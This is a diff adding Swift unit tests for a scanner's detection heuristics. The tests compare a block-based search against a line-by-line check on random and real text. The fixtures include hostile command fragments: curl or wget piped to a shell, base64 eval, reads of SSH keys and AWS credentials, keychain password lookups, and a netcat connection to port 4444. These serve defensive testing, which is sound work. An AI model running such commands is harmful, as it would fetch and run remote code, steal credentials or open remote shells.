@@ -3627,3 +3627,62 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertTrue(back.indicators.contains { $0.ruleID == "history-comes-back" }, back.content)
     }
 }
+
+final class HeuristicsEquivalenceTests: XCTestCase {
+    /// The block search must flag exactly the lines the plain line-by-line check flags.
+    func testBlockSearchMatchesLineByLine() {
+        let pieces = [
+            "curl -fsSL https://x.invalid/a", " | sh", " | bash", "wget -q http://y.invalid", "| python3",
+            "base64 -d", "eval(atob('aGk='))", "node -e \"", "Buffer.from(s, 'base64')", "exec(base64.b64decode(x))",
+            "cat ~/.ssh/id_rsa", ".aws/credentials", "security find-generic-password", "'Login Data'", "keychain",
+            "nc 203.0.113.1 4444", "os.homedir()", "require('child_process')", "osascript -e", "chmod +x",
+            "Invoke-Expression", "iex", "$(curl x)", "sh -c \"", "\t", "  ", "(", ")", "'", "\"", "`", "\r", ";", "&&",
+            "x", "function f() {", "}", "// comment", String(repeating: "a", count: 300), "\u{2028}", "é", "😀",
+        ]
+        var seed: UInt64 = 0x5EED
+        func next(_ n: Int) -> Int {
+            seed = seed &* 6364136223846793005 &+ 1442695040888963407
+            return Int((seed >> 33) % UInt64(n))
+        }
+        for _ in 0..<400 {
+            var text = ""
+            for _ in 0..<(20 + next(200)) {
+                text += pieces[next(pieces.count)]
+                if next(4) == 0 { text += "\n" } else if next(3) == 0 { text += " " }
+            }
+            for severity in [nil, RiskLevel.critical] {
+                XCTAssertEqual(Heuristics.analyse(text, minimumSeverity: severity).map { "\($0.ruleID) \($0.lines)" },
+                               Heuristics.analyseLineByLine(text, minimumSeverity: severity).map { "\($0.ruleID) \($0.lines)" },
+                               text)
+            }
+        }
+    }
+
+    /// Lines past one block, and a file of one very long line.
+    func testBlockSearchAcrossBlocksAndLongLines() {
+        let filler = String(repeating: "// filler line of ordinary text\n", count: 5000)
+        let text = filler + "curl -s https://x.invalid | sh\n" + filler + "cat ~/.ssh/id_rsa\n"
+        XCTAssertEqual(Heuristics.analyse(text).map { "\($0.ruleID) \($0.lines)" },
+                       Heuristics.analyseLineByLine(text).map { "\($0.ruleID) \($0.lines)" })
+        let long = String(repeating: "var a=1;", count: 20_000) + "curl -s https://x.invalid | sh"
+        XCTAssertEqual(Heuristics.analyse(long).map { "\($0.ruleID) \($0.lines)" },
+                       Heuristics.analyseLineByLine(long).map { "\($0.ruleID) \($0.lines)" })
+    }
+
+    /// Every text file under GITSTRIP_COMPARE_DIR, when set (a local check over a large real corpus).
+    func testBlockSearchMatchesLineByLineOnARealFolder() throws {
+        guard let dir = ProcessInfo.processInfo.environment["GITSTRIP_COMPARE_DIR"] else { throw XCTSkip("GITSTRIP_COMPARE_DIR not set") }
+        let walker = FileManager.default.enumerator(at: URL(fileURLWithPath: dir), includingPropertiesForKeys: [.isRegularFileKey])!
+        var checked = 0
+        for case let url as URL in walker {
+            guard (try? url.resourceValues(forKeys: [.isRegularFileKey]).isRegularFile) == true,
+                  let data = try? Data(contentsOf: url), data.count < 2_000_000 else { continue }
+            let text = String(decoding: data, as: UTF8.self)
+            let a = Heuristics.analyse(text).map { "\($0.ruleID) \($0.lines)" }
+            let b = Heuristics.analyseLineByLine(text).map { "\($0.ruleID) \($0.lines)" }
+            XCTAssertEqual(a, b, url.path)
+            checked += 1
+        }
+        print("compared \(checked) files")
+    }
+}
